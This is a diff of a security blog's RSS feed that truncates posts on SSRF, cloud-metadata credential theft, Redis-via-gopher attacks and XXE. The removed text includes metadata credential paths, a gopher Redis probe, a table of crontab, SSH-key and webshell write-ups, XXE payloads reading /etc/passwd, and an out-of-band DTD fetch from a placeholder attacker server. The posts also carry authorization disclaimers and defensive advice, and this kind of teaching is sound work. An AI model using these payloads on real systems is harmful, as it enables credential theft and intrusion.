@@ -1,87 +1,6 @@
 <?xml version="1.0" encoding="utf-8" standalone="yes"?><rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom"><channel><title>SSRF on SoulJian</title><link>https://www.souljian.cn/tags/ssrf/</link><description>Recent content in SSRF on SoulJian</description><generator>Hugo -- gohugo.io</generator><language>zh-cn</language><lastBuildDate>Sat, 28 Nov 2026 23:15:00 +0800</lastBuildDate><atom:link href="https://www.souljian.cn/tags/ssrf/index.xml" rel="self" type="application/rss+xml"/><item><title>云 metadata SSRF：169.254.169.254 这条链怎么成立</title><link>https://www.souljian.cn/p/751088324/</link><pubDate>Sat, 28 Nov 2026 23:15:00 +0800</pubDate><guid>https://www.souljian.cn/p/751088324/</guid><description>&lt;p&gt;&lt;strong&gt;只对自有靶场或已获书面授权的目标使用，请勿用于非法用途。&lt;/strong&gt;&lt;/p&gt;
 &lt;h2 id="它是什么"&gt;它是什么
-&lt;/h2&gt;&lt;p&gt;云厂商给每个实例一个内部地址（常见 &lt;code&gt;169.254.169.254&lt;/code&gt;），实例里的程序可以不带凭据访问，用来取&lt;strong&gt;实例角色凭据、临时 AK、用户数据&lt;/strong&gt;。设计初衷是方便，代价是：&lt;strong&gt;任何能发起 HTTP 请求的地方，都能读到它&lt;/strong&gt;。&lt;/p&gt;
-&lt;h2 id="各家的差异"&gt;各家的差异
-&lt;/h2&gt;&lt;table&gt;
-&lt;thead&gt;
-&lt;tr&gt;
-&lt;th&gt;环境&lt;/th&gt;
-&lt;th&gt;路径&lt;/th&gt;
-&lt;th&gt;拿到什么&lt;/th&gt;
-&lt;/tr&gt;
-&lt;/thead&gt;
-&lt;tbody&gt;
-&lt;tr&gt;
-&lt;td&gt;AWS EC2 (IMDSv1)&lt;/td&gt;
-&lt;td&gt;&lt;code&gt;/latest/meta-data/iam/security-credentials/&amp;lt;role&amp;gt;&lt;/code&gt;&lt;/td&gt;
-&lt;td&gt;临时 AK/SK + token&lt;/td&gt;
-&lt;/tr&gt;
-&lt;tr&gt;
-&lt;td&gt;AWS EC2 (IMDSv2)&lt;/td&gt;
-&lt;td&gt;需先 PUT 取 token，再带 header 请求&lt;/td&gt;
-&lt;td&gt;同上，但需要能自定义请求头&lt;/td&gt;
-&lt;/tr&gt;
-&lt;tr&gt;
-&lt;td&gt;阿里云 ECS&lt;/td&gt;
-&lt;td&gt;&lt;code&gt;/latest/meta-data/&lt;/code&gt; 与 &lt;code&gt;/latest/user-data&lt;/code&gt;&lt;/td&gt;
-&lt;td&gt;实例信息，部分场景含角色凭据&lt;/td&gt;
-&lt;/tr&gt;
-&lt;tr&gt;
-&lt;td&gt;腾讯云 CVM&lt;/td&gt;
-&lt;td&gt;&lt;code&gt;/latest/meta-data/&lt;/code&gt;&lt;/td&gt;
-&lt;td&gt;实例信息&lt;/td&gt;
-&lt;/tr&gt;
-&lt;tr&gt;
-&lt;td&gt;华为云 ECS&lt;/td&gt;
-&lt;td&gt;&lt;code&gt;/openstack/latest/meta_data.json&lt;/code&gt;&lt;/td&gt;
-&lt;td&gt;实例信息&lt;/td&gt;
-&lt;/tr&gt;
-&lt;/tbody&gt;
-&lt;/table&gt;
-&lt;p&gt;关键差别：&lt;strong&gt;IMDSv1 一个 GET 就够，IMDSv2 要求先拿 token&lt;/strong&gt;。所以很多&amp;quot;SSRF 打 metadata&amp;quot;的 exp 在 IMDSv2 环境里失效，不是思路错，是版本不同。&lt;/p&gt;
-&lt;h2 id="从-ssrf-到凭据的三步"&gt;从 SSRF 到凭据的三步
-&lt;/h2&gt;&lt;ol&gt;
-&lt;li&gt;&lt;strong&gt;确认能出网到内网地址&lt;/strong&gt;：&lt;code&gt;http://169.254.169.254/latest/meta-data/&lt;/code&gt; 返回目录列表即成立。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;枚举角色名&lt;/strong&gt;：访问 &lt;code&gt;.../iam/security-credentials/&lt;/code&gt; 会返回角色名列表。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;取凭据&lt;/strong&gt;：拼上角色名，返回 JSON 里含 &lt;code&gt;AccessKeyId&lt;/code&gt;、&lt;code&gt;SecretAccessKey&lt;/code&gt;、&lt;code&gt;Token&lt;/code&gt;。&lt;/li&gt;
-&lt;/ol&gt;
-&lt;p&gt;拿到临时凭据后，按 &lt;a class="link" href="https://www.souljian.cn/p/751088322/" &gt;云 AK/SK 泄露&lt;/a&gt; 的流程判断权限范围。&lt;/p&gt;
-&lt;h2 id="常见绕过与限制"&gt;常见绕过与限制
-&lt;/h2&gt;&lt;table&gt;
-&lt;thead&gt;
-&lt;tr&gt;
-&lt;th&gt;限制&lt;/th&gt;
-&lt;th&gt;绕过思路&lt;/th&gt;
-&lt;/tr&gt;
-&lt;/thead&gt;
-&lt;tbody&gt;
-&lt;tr&gt;
-&lt;td&gt;只允许 http 协议&lt;/td&gt;
-&lt;td&gt;用 &lt;code&gt;gopher&lt;/code&gt; 构造原始请求（见 &lt;a class="link" href="https://www.souljian.cn/p/751088187/" &gt;SSRF 打 Redis&lt;/a&gt;）&lt;/td&gt;
-&lt;/tr&gt;
-&lt;tr&gt;
-&lt;td&gt;域名黑名单&lt;/td&gt;
-&lt;td&gt;用 IP 直连、八进制/十六进制 IP、&lt;code&gt;[::]&lt;/code&gt; 写法&lt;/td&gt;
-&lt;/tr&gt;
-&lt;tr&gt;
-&lt;td&gt;只允许特定域名&lt;/td&gt;
-&lt;td&gt;DNS 重绑定（自建 DNS 先解析到白名单域名再指向内网）&lt;/td&gt;
-&lt;/tr&gt;
-&lt;tr&gt;
-&lt;td&gt;IMDSv2&lt;/td&gt;
-&lt;td&gt;需要能控制请求方法与 header，多数 SSRF 做不到&lt;/td&gt;
-&lt;/tr&gt;
-&lt;/tbody&gt;
-&lt;/table&gt;
-&lt;h2 id="防守侧怎么做"&gt;防守侧怎么做
-&lt;/h2&gt;&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;强制 IMDSv2&lt;/strong&gt;：AWS 可通过实例元数据选项设置 &lt;code&gt;HttpTokens=required&lt;/code&gt;，这是最有效的一招。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;限制实例角色权限&lt;/strong&gt;：元数据里的凭据权限 = 实例角色权限。角色只给最小范围，泄露的损失就有限。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;出网管控&lt;/strong&gt;：业务容器/实例不应能直连 &lt;code&gt;169.254.169.254&lt;/code&gt;，在出口做限制。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;检测&lt;/strong&gt;：内网流量里出现对 &lt;code&gt;169.254.169.254&lt;/code&gt; 的访问，且来源是 Web 应用进程，直接告警。&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;延伸阅读：&lt;a class="link" href="https://www.souljian.cn/p/751088171/" &gt;SSRF深入实战&lt;/a&gt; · &lt;a class="link" href="https://www.souljian.cn/p/751088187/" &gt;SSRF 打 Redis&lt;/a&gt; · &lt;a class="link" href="https://www.souljian.cn/p/751088322/" &gt;云 AK/SK 泄露&lt;/a&gt; · &lt;a class="link" href="https://www.souljian.cn/p/751088323/" &gt;对象存储公共桶&lt;/a&gt;&lt;/p&gt;
-&lt;img src="https://www.souljian.cn/img/metadata-ssrf-chain.svg" alt="SSRF 打云 metadata 的三步链路"&gt;</description></item><item><title>CSRF与SSRF入门（原理对比与防御）</title><link>https://www.souljian.cn/p/751088116/</link><pubDate>Sat, 29 Aug 2026 14:00:00 +0800</pubDate><guid>https://www.souljian.cn/p/751088116/</guid><description>&lt;h2 id="一csrf-vs-ssrf-核心区别"&gt;一、CSRF vs SSRF 核心区别
+&lt;/h2&gt;&lt;p&gt;云厂商给每个实例一个内部地址（常见 &lt;code&gt;169.254.169.254&lt;/code&gt;），实例里的程序可以不带凭据访问，用来取&lt;strong&gt;实例角色凭据、临时 AK、用户数据&lt;/strong&gt;。设计初衷是方便，代价是：&lt;strong&gt;任何能发起 HTTP 请求的地方，都能读到它&lt;/strong&gt;。&lt;/p&gt;</description></item><item><title>CSRF与SSRF入门（原理对比与防御）</title><link>https://www.souljian.cn/p/751088116/</link><pubDate>Sat, 29 Aug 2026 14:00:00 +0800</pubDate><guid>https://www.souljian.cn/p/751088116/</guid><description>&lt;h2 id="一csrf-vs-ssrf-核心区别"&gt;一、CSRF vs SSRF 核心区别
 &lt;/h2&gt;&lt;figure class="codeblock" data-lang="终端 / 文本"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-text" data-lang="text"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;CSRF（Cross-Site Request Forgery）：
 &lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt; 受害者浏览器 → 被攻击的服务器
 &lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt; 攻击者利用受害者的身份发起请求
@@ -124,73 +43,11 @@
 &lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt;10&lt;/span&gt;&lt;span class="cl"&gt; ③ 禁止内网 IP
 &lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt;11&lt;/span&gt;&lt;span class="cl"&gt; ④ 网络层隔离&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
 &lt;h2 id="五小结"&gt;五、小结
-&lt;/h2&gt;&lt;p&gt;CSRF 利用的是&lt;strong&gt;浏览器自动携带 Cookie&lt;/strong&gt; 的机制，SSRF 利用的是&lt;strong&gt;服务器代理请求&lt;/strong&gt; 的机制。两者名字相似但原理完全不同，防御方式也完全不同。&lt;/p&gt;
-&lt;p&gt;延伸阅读：&lt;a class="link" href="https://www.souljian.cn/p/ssrf-exploitation-bypass/" &gt;SSRF深入实战&lt;/a&gt; · &lt;a class="link" href="https://www.souljian.cn/p/751088191/" &gt;XSS 打 CSRF&lt;/a&gt; · &lt;a class="link" href="https://www.souljian.cn/p/751088187/" &gt;SSRF 打 Redis&lt;/a&gt; · &lt;a class="link" href="https://www.souljian.cn/p/751088173/" &gt;XSS 原理&lt;/a&gt;&lt;/p&gt;</description></item><item><title>SSRF 打 Redis：gopher 协议这条链怎么成立</title><link>https://www.souljian.cn/p/751088187/</link><pubDate>Sat, 29 Aug 2026 14:00:00 +0800</pubDate><guid>https://www.souljian.cn/p/751088187/</guid><description>&lt;h2 id="链路成立需要三个条件"&gt;链路成立需要三个条件
+&lt;/h2&gt;&lt;p&gt;CSRF 利用的是&lt;strong&gt;浏览器自动携带 Cookie&lt;/strong&gt; 的机制，SSRF 利用的是&lt;strong&gt;服务器代理请求&lt;/strong&gt; 的机制。两者名字相似但原理完全不同，防御方式也完全不同。&lt;/p&gt;</description></item><item><title>SSRF 打 Redis：gopher 协议这条链怎么成立</title><link>https://www.souljian.cn/p/751088187/</link><pubDate>Sat, 29 Aug 2026 14:00:00 +0800</pubDate><guid>https://www.souljian.cn/p/751088187/</guid><description>&lt;h2 id="链路成立需要三个条件"&gt;链路成立需要三个条件
 &lt;/h2&gt;&lt;figure class="codeblock" data-lang="终端 / 文本"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-text" data-lang="text"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;① SSRF 能发任意协议请求（至少支持 gopher 或 dict）
 &lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;② 目标内网有未授权 Redis（6379）
 &lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;③ Redis 有写权限（非 protected 配置、能写文件）&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
-&lt;p&gt;三个缺一个都断。&lt;strong&gt;实战里最常见的断点是第①条&lt;/strong&gt;：很多 SSRF 只允许 http/https，gopher 被禁。&lt;/p&gt;
-&lt;h2 id="先判-ssrf-支不支持-gopher"&gt;先判 SSRF 支不支持 gopher
-&lt;/h2&gt;&lt;p&gt;用一条只发不写的请求测：&lt;/p&gt;
-&lt;figure class="codeblock" data-lang="终端 / 文本"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-text" data-lang="text"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;gopher://127.0.0.1:6379/_PING%0d%0a&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
-&lt;p&gt;返回 &lt;code&gt;+PONG&lt;/code&gt;（或响应里出现 &lt;code&gt;PONG&lt;/code&gt;）就说明 gopher 通、Redis 也裸着。这一步不改任何数据，是最安全的验证。&lt;/p&gt;
-&lt;p&gt;不支持 gopher 时，有的环境可以用 &lt;code&gt;dict://127.0.0.1:6379/info&lt;/code&gt; 拿到 Redis 信息。&lt;/p&gt;
-&lt;h2 id="之后能干什么"&gt;之后能干什么
-&lt;/h2&gt;&lt;table&gt;
-&lt;thead&gt;
-&lt;tr&gt;
-&lt;th&gt;目标&lt;/th&gt;
-&lt;th&gt;需要的前提&lt;/th&gt;
-&lt;th&gt;说明&lt;/th&gt;
-&lt;/tr&gt;
-&lt;/thead&gt;
-&lt;tbody&gt;
-&lt;tr&gt;
-&lt;td&gt;写 crontab&lt;/td&gt;
-&lt;td&gt;Redis 进程以 root 跑、目标有 cron&lt;/td&gt;
-&lt;td&gt;写 &lt;code&gt;/var/spool/cron/root&lt;/code&gt;，等一分钟回连&lt;/td&gt;
-&lt;/tr&gt;
-&lt;tr&gt;
-&lt;td&gt;写 SSH 公钥&lt;/td&gt;
-&lt;td&gt;目标开了 SSH、允许密钥登录&lt;/td&gt;
-&lt;td&gt;写 &lt;code&gt;/root/.ssh/authorized_keys&lt;/code&gt;&lt;/td&gt;
-&lt;/tr&gt;
-&lt;tr&gt;
-&lt;td&gt;写 webshell&lt;/td&gt;
-&lt;td&gt;知道 web 根目录、目录可写&lt;/td&gt;
-&lt;td&gt;写 &lt;code&gt;.php&lt;/code&gt; 文件，再通过 SSRF 或外网访问触发&lt;/td&gt;
-&lt;/tr&gt;
-&lt;tr&gt;
-&lt;td&gt;主从复制 RCE&lt;/td&gt;
-&lt;td&gt;Redis 4.x/5.x、能出网&lt;/td&gt;
-&lt;td&gt;伪造 master 加载恶意模块&lt;/td&gt;
-&lt;/tr&gt;
-&lt;/tbody&gt;
-&lt;/table&gt;
-&lt;p&gt;写文件这条链路的核心是 Redis 的 &lt;code&gt;CONFIG SET dir&lt;/code&gt; + &lt;code&gt;CONFIG SET dbfilename&lt;/code&gt; + &lt;code&gt;SET&lt;/code&gt; + &lt;code&gt;SAVE&lt;/code&gt; 四步，用 gopher 一次性把命令串发过去（每条以 &lt;code&gt;\r\n&lt;/code&gt; 结尾，URL 里编码成 &lt;code&gt;%0d%0a&lt;/code&gt;）。&lt;/p&gt;
-&lt;h2 id="打不通怎么查"&gt;打不通怎么查
-&lt;/h2&gt;&lt;ol&gt;
-&lt;li&gt;&lt;strong&gt;响应里没有 &lt;code&gt;+PONG&lt;/code&gt;&lt;/strong&gt;：gopher 被禁，或 6379 不可达，链断了。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Redis 回 &lt;code&gt;NOAUTH&lt;/code&gt;&lt;/strong&gt;：设了密码，需要先 &lt;code&gt;AUTH&lt;/code&gt;（gopher 里第一条就发它）。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;&lt;code&gt;CONFIG&lt;/code&gt; 被禁用&lt;/strong&gt;：管理员执行过 &lt;code&gt;rename-command CONFIG &amp;quot;&amp;quot;&lt;/code&gt;，写文件这条路死，只能试主从复制。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;写成功但没执行&lt;/strong&gt;：路径不对（cron 目录随发行版不同）、或文件权限/属主不对。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;&lt;code&gt;SAVE&lt;/code&gt; 报错&lt;/strong&gt;：磁盘只读、或 &lt;code&gt;dbfilename&lt;/code&gt; 目录不可写。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;回连不上&lt;/strong&gt;：出网被限制，改成写本地文件或盲打。&lt;/li&gt;
-&lt;/ol&gt;
-&lt;h2 id="四层防御都要做"&gt;四层防御（都要做）
-&lt;/h2&gt;&lt;ol&gt;
-&lt;li&gt;&lt;strong&gt;SSRF 侧&lt;/strong&gt;：协议白名单（只允许 http/https）、目标地址白名单、禁内网段与 &lt;code&gt;127.0.0.1&lt;/code&gt;、禁 30x 跳转&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Redis 侧&lt;/strong&gt;：&lt;code&gt;bind 127.0.0.1&lt;/code&gt;、&lt;code&gt;requirepass&lt;/code&gt;、&lt;code&gt;rename-command CONFIG &amp;quot;&amp;quot;&lt;/code&gt;、非 root 运行&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;网络侧&lt;/strong&gt;：内网分段，Web 服务器不能直接访问数据层&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;检测侧&lt;/strong&gt;：监控 &lt;code&gt;CONFIG SET dir&lt;/code&gt; 这类命令，和异常的文件写入&lt;/li&gt;
-&lt;/ol&gt;
-&lt;h2 id="常见误解"&gt;常见误解
-&lt;/h2&gt;&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;「SSRF 只是探测内网」&lt;/strong&gt;：配合 Redis、FastCGI、内网 HTTP 管理口，能直接变 RCE。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;「Redis 设了密码就安全」&lt;/strong&gt;：弱口令 + CONFIG 没禁，一样能写文件。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;「内网 Redis 没人扫」&lt;/strong&gt;：这条链的全部价值就在于内网 Redis 通常没人管。&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;延伸阅读：&lt;a class="link" href="https://www.souljian.cn/p/ssrf-exploitation-bypass/" &gt;SSRF深入实战&lt;/a&gt; · &lt;a class="link" href="https://www.souljian.cn/p/751088191/" &gt;XSS 打 CSRF&lt;/a&gt; · &lt;a class="link" href="https://www.souljian.cn/p/751088116/" &gt;CSRF与SSRF入门&lt;/a&gt; · &lt;a class="link" href="https://www.souljian.cn/p/751088173/" &gt;XSS 原理&lt;/a&gt;&lt;/p&gt;</description></item><item><title>SSRF深入实战：利用面与绕过手法</title><link>https://www.souljian.cn/p/ssrf-exploitation-bypass/</link><pubDate>Sat, 29 Aug 2026 14:00:00 +0800</pubDate><guid>https://www.souljian.cn/p/ssrf-exploitation-bypass/</guid><description>&lt;h2 id="一ssrf-原理"&gt;一、SSRF 原理
+&lt;p&gt;三个缺一个都断。&lt;strong&gt;实战里最常见的断点是第①条&lt;/strong&gt;：很多 SSRF 只允许 http/https，gopher 被禁。&lt;/p&gt;</description></item><item><title>SSRF深入实战：利用面与绕过手法</title><link>https://www.souljian.cn/p/ssrf-exploitation-bypass/</link><pubDate>Sat, 29 Aug 2026 14:00:00 +0800</pubDate><guid>https://www.souljian.cn/p/ssrf-exploitation-bypass/</guid><description>&lt;h2 id="一ssrf-原理"&gt;一、SSRF 原理
 &lt;/h2&gt;&lt;figure class="codeblock" data-lang="终端 / 文本"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-text" data-lang="text"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;SSRF（Server-Side Request Forgery）：
 &lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;服务器代替用户请求指定的 URL。攻击者控制 URL 参数，
 &lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;让服务器请求内网地址或云元数据。&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
@@ -243,66 +100,6 @@
 &lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;4. 网络层隔离（SSRF 出口在独立子网）
 &lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;5. 云元数据使用 IMDSv2（要求 Token）&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
 &lt;h2 id="七小结"&gt;七、小结
-&lt;/h2&gt;&lt;p&gt;SSRF 的危害不仅在于&amp;quot;探测内网&amp;quot;，更在于&lt;strong&gt;打到内网未授权服务&lt;/strong&gt;（Redis/MQ/K8s API/云元数据）→ Getshell。防御关键是&lt;strong&gt;URL 白名单 + 协议限制 + 网络隔离&lt;/strong&gt;。&lt;/p&gt;
-&lt;h2 id="补充几个容易漏的入口"&gt;补充几个容易漏的入口
-&lt;/h2&gt;&lt;figure class="codeblock" data-lang="终端 / 文本"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-text" data-lang="text"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;s3://bucket/file 云存储对象，命中后能读桶内文件
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;HTTP/2 与 h2c 部分组件只对 HTTP/1.1 做校验
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;127.1 / 127.2 127.0.0.1 的短写，绕过黑名单常见
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;gopher://127.0.0.1:6379/_ 直接对 Redis 发原生命令&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
-&lt;p&gt;gopher 是 SSRF 里最值钱的协议：它能发任意 TCP 载荷，等于把内网的 Redis、MySQL、FastCGI 都变成可写目标。&lt;/p&gt;
-&lt;p&gt;延伸阅读：&lt;a class="link" href="https://www.souljian.cn/p/751088116/" &gt;CSRF与SSRF入门&lt;/a&gt; · &lt;a class="link" href="https://www.souljian.cn/p/751088187/" &gt;SSRF 打 Redis&lt;/a&gt; · &lt;a class="link" href="https://www.souljian.cn/p/751088173/" &gt;XSS 原理&lt;/a&gt;&lt;/p&gt;</description></item><item><title>XXE：读文件、SSRF 与三个必查的入口</title><link>https://www.souljian.cn/p/751088137/</link><pubDate>Sat, 29 Aug 2026 14:00:00 +0800</pubDate><guid>https://www.souljian.cn/p/751088137/</guid><description>&lt;p&gt;&lt;strong&gt;只对自有靶场或已获书面授权的目标使用，请勿用于非法用途。&lt;/strong&gt;&lt;/p&gt;
+&lt;/h2&gt;&lt;p&gt;SSRF 的危害不仅在于&amp;quot;探测内网&amp;quot;，更在于&lt;strong&gt;打到内网未授权服务&lt;/strong&gt;（Redis/MQ/K8s API/云元数据）→ Getshell。防御关键是&lt;strong&gt;URL 白名单 + 协议限制 + 网络隔离&lt;/strong&gt;。&lt;/p&gt;</description></item><item><title>XXE：读文件、SSRF 与三个必查的入口</title><link>https://www.souljian.cn/p/751088137/</link><pubDate>Sat, 29 Aug 2026 14:00:00 +0800</pubDate><guid>https://www.souljian.cn/p/751088137/</guid><description>&lt;p&gt;&lt;strong&gt;只对自有靶场或已获书面授权的目标使用，请勿用于非法用途。&lt;/strong&gt;&lt;/p&gt;
 &lt;h2 id="本质"&gt;本质
-&lt;/h2&gt;&lt;p&gt;XML 解析器支持「外部实体」：&lt;code&gt;&amp;lt;!ENTITY xxe SYSTEM &amp;quot;file:///etc/passwd&amp;quot;&amp;gt;&lt;/code&gt;。解析时会把文件内容填进 &lt;code&gt;&amp;amp;xxe;&lt;/code&gt;，如果这个值被回显或带进后续请求，就泄露了。&lt;/p&gt;
-&lt;h2 id="最小验证"&gt;最小验证
-&lt;/h2&gt;&lt;figure class="codeblock" data-lang="XML"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-xml" data-lang="xml"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="cp"&gt;&amp;lt;?xml version=&amp;#34;1.0&amp;#34;?&amp;gt;&lt;/span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="cp"&gt;&amp;lt;!DOCTYPE foo [&amp;lt;!ENTITY xxe SYSTEM &amp;#34;file:///etc/passwd&amp;#34;&amp;gt;&lt;/span&gt;]&amp;gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="nt"&gt;&amp;lt;foo&amp;gt;&lt;/span&gt;&lt;span class="ni"&gt;&amp;amp;xxe;&lt;/span&gt;&lt;span class="nt"&gt;&amp;lt;/foo&amp;gt;&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
-&lt;p&gt;回显里出现 &lt;code&gt;root:x:0:0&lt;/code&gt; 就是通了。读不了 &lt;code&gt;/etc/passwd&lt;/code&gt;（Windows 环境）就换 &lt;code&gt;file:///c:/windows/win.ini&lt;/code&gt;。&lt;/p&gt;
-&lt;p&gt;&lt;strong&gt;先读无害文件&lt;/strong&gt;，别一上来就打内网端口，容易触发告警也说不清。&lt;/p&gt;
-&lt;h2 id="盲打不回显"&gt;盲打（不回显）
-&lt;/h2&gt;&lt;p&gt;目标不回显 XML 解析结果，就把内容外带出去：&lt;/p&gt;
-&lt;figure class="codeblock" data-lang="XML"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-xml" data-lang="xml"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="cp"&gt;&amp;lt;!DOCTYPE foo [&amp;lt;!ENTITY % p SYSTEM &amp;#34;http://your-server/e.dtd&amp;#34;&amp;gt;&lt;/span&gt; %p;]&amp;gt;&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
-&lt;p&gt;&lt;code&gt;e.dtd&lt;/code&gt; 里再定义参数实体，把文件内容拼进 URL 发回来。这是「盲 XXE + OOB」，需要你有可控的 HTTP 服务或 DNSLog。&lt;/p&gt;
-&lt;p&gt;另一条路：外部实体指向内网地址 → &lt;strong&gt;XXE 变 SSRF&lt;/strong&gt;，探测内网端口、读云元数据接口（&lt;code&gt;169.254.169.254&lt;/code&gt;）。&lt;/p&gt;
-&lt;h2 id="三类高发入口"&gt;三类高发入口
-&lt;/h2&gt;&lt;ol&gt;
-&lt;li&gt;&lt;strong&gt;SOAP / WebService 接口&lt;/strong&gt;：老系统一堆，XML 是主协议。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;文件上传解析&lt;/strong&gt;：DOCX/XLSX/PPTX/SVG 都是 XML 包，上传后服务端解析就中。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;数据同步、支付回调&lt;/strong&gt;：银企直连、海关报文这类接口大量用 XML。&lt;/li&gt;
-&lt;/ol&gt;
-&lt;p&gt;JSON 接口一般没有，除非它同时支持 XML（把 &lt;code&gt;Content-Type&lt;/code&gt; 换一下试试）。&lt;/p&gt;
-&lt;h2 id="各语言怎么关"&gt;各语言怎么关
-&lt;/h2&gt;&lt;table&gt;
-&lt;thead&gt;
-&lt;tr&gt;
-&lt;th&gt;语言&lt;/th&gt;
-&lt;th&gt;关键动作&lt;/th&gt;
-&lt;/tr&gt;
-&lt;/thead&gt;
-&lt;tbody&gt;
-&lt;tr&gt;
-&lt;td&gt;Java&lt;/td&gt;
-&lt;td&gt;&lt;code&gt;setFeature(&amp;quot;http://apache.org/xml/features/disallow-doctype-decl&amp;quot;, true)&lt;/code&gt;&lt;/td&gt;
-&lt;/tr&gt;
-&lt;tr&gt;
-&lt;td&gt;PHP&lt;/td&gt;
-&lt;td&gt;PHP 8 起 libxml 默认不加载外部实体；老版本用 &lt;code&gt;libxml_disable_entity_loader(true)&lt;/code&gt;&lt;/td&gt;
-&lt;/tr&gt;
-&lt;tr&gt;
-&lt;td&gt;Python&lt;/td&gt;
-&lt;td&gt;&lt;code&gt;lxml&lt;/code&gt; 用 &lt;code&gt;resolve_entities=False&lt;/code&gt;；&lt;code&gt;xml.etree&lt;/code&gt; 默认不解析外部实体&lt;/td&gt;
-&lt;/tr&gt;
-&lt;tr&gt;
-&lt;td&gt;.NET&lt;/td&gt;
-&lt;td&gt;&lt;code&gt;XmlReaderSettings { DtdProcessing = Prohibit }&lt;/code&gt;&lt;/td&gt;
-&lt;/tr&gt;
-&lt;/tbody&gt;
-&lt;/table&gt;
-&lt;p&gt;最省事的做法：&lt;strong&gt;接口只收 JSON，拒收 XML&lt;/strong&gt;；必须收 XML 就关 DOCTYPE。&lt;/p&gt;
-&lt;h2 id="常见误解"&gt;常见误解
-&lt;/h2&gt;&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;「用了 JSON 就没 XXE」&lt;/strong&gt;：只要还支持 XML，风险就在。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;「没有回显就打不了」&lt;/strong&gt;：盲打 + OOB 一样能读文件，只是慢。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;「XXE 只是读文件」&lt;/strong&gt;：还能 SSRF、DoS（十亿笑声攻击）、在特定 JDK 下 RCE。&lt;/li&gt;
-&lt;/ul&gt;
